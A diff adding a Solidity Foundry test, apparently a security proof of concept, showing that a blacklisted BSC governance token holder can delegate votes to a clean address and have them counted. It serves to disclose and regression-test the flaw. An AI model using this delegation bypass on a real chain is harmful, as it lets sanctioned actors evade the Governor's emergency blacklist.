@@ -1,0 +1,76 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.17;
+
+import "forge-std/Test.sol";
+import "../contracts/BSCGovernor.sol";
+import "../contracts/GovToken.sol";
+import "../contracts/StakeHub.sol";
+import "./utils/Deployer.sol";
+
+/// @dev Fork-only regression PoC: Governor blocks the blacklisted token owner,
+///      but GovToken delegation is not checked against that blacklist. The
+///      clean delegatee can still exercise the blacklisted owner's voting power.
+contract GovernorBlacklistDelegationPoC is Deployer {
+    address private constant GOVERNOR_PROTECTOR = 0x08E68Ec70FA3b629784fDB28887e206ce8561E08;
+
+    function setUp() public {
+        vm.mockCall(address(0x66), bytes(""), hex"01");
+    }
+
+    function testBlacklistedHolderCanVoteThroughCleanDelegatee() public {
+        (address validator,,,) = _createValidator(2_000 ether);
+
+        // A separate, unblacklisted proposer creates a valid active proposal.
+        address proposer = _getNextUserAddress();
+        vm.deal(proposer, 20_000_000 ether);
+        vm.startPrank(proposer);
+        stakeHub.delegate{value: 10_000_000 ether}(validator, false);
+        govToken.delegate(proposer);
+        vm.stopPrank();
+
+        // The soon-to-be-blacklisted holder acquires real govBNB voting power.
+        address holder = _getNextUserAddress();
+        address cleanDelegatee = _getNextUserAddress();
+        vm.deal(holder, 200_000 ether);
+        vm.prank(holder);
+        stakeHub.delegate{value: 100_000 ether}(validator, false);
+        uint256 holderBalance = govToken.balanceOf(holder);
+        assertGt(holderBalance, 0, "holder must receive govBNB");
+
+        // Emergency blacklist is applied to the actual token holder.
+        vm.prank(GOVERNOR_PROTECTOR);
+        governor.addToBlackList(holder);
+        assertTrue(governor.blackList(holder), "holder must be blacklisted");
+
+        // The blacklisted holder can still delegate their complete voting power
+        // because GovToken.delegate has no Governor blacklist check.
+        vm.prank(holder);
+        govToken.delegate(cleanDelegatee);
+        assertEq(govToken.getVotes(cleanDelegatee), holderBalance, "delegated votes remain live");
+
+        address[] memory targets = new address[](1);
+        targets[0] = GOV_HUB_ADDR;
+        uint256[] memory values = new uint256[](1);
+        bytes[] memory calldatas = new bytes[](1);
+        string memory description = "blacklisted delegator vote bypass";
+
+        vm.roll(block.number + 1);
+        vm.prank(proposer);
+        uint256 proposalId = governor.propose(targets, values, calldatas, description);
+
+        vm.roll(block.number + 1);
+        vm.warp(block.timestamp + 3);
+
+        // Baseline: the blacklisted holder cannot cast directly.
+        vm.prank(holder);
+        vm.expectRevert(BSCGovernor.InBlackList.selector);
+        governor.castVote(proposalId, 1);
+
+        // Impact: a clean delegatee casts a vote weighted by the blacklisted
+        // holder's full delegated balance.
+        vm.prank(cleanDelegatee);
+        uint256 countedWeight = governor.castVote(proposalId, 1);
+        assertEq(countedWeight, holderBalance, "blacklisted holder's votes were counted");
+        assertTrue(governor.hasVoted(proposalId, cleanDelegatee), "clean delegatee's ballot was recorded");
+    }
+}
